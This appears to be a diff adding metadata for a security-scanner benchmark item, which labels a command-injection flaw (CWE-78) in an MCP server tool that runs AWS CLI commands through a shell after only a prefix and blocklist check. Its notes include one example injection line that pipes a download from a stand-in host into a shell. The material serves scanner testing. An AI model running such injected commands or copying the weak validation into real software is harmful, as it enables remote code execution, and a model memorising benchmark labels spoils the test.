@@ -1,0 +1,20 @@
+id: cmdi-py-002
+title: "AWS CLI command checked by a prefix and blocklist, then run with create_subprocess_shell"
+language: py
+sdk: mcp-python-sdk
+class: CMDI
+difficulty: hard
+twin_of: null
+origin: derived-from-cve
+reference: "https://nvd.nist.gov/vuln/detail/CVE-2025-5277"
+labels:
+  - class: CMDI
+    cwe: CWE-78
+    tool: execute_aws_command
+    source: { file: server.py, line: 9, param: command }
+    sink: { file: aws_tools/executor.py, line: 8 }
+notes: >
+  Pattern of CVE-2025-5277 (aws-mcp-server < 1.3.0), re-implemented minimally. command -> run_aws_command() in
+  aws_tools/executor.py -> validate_aws_command() only checks a leading 'aws ' and a word blocklist ->
+  asyncio.create_subprocess_shell(command). 'aws s3 ls; curl evil.sh | sh' passes validation. A scanner must not
+  treat the blocklist as a sanitiser.
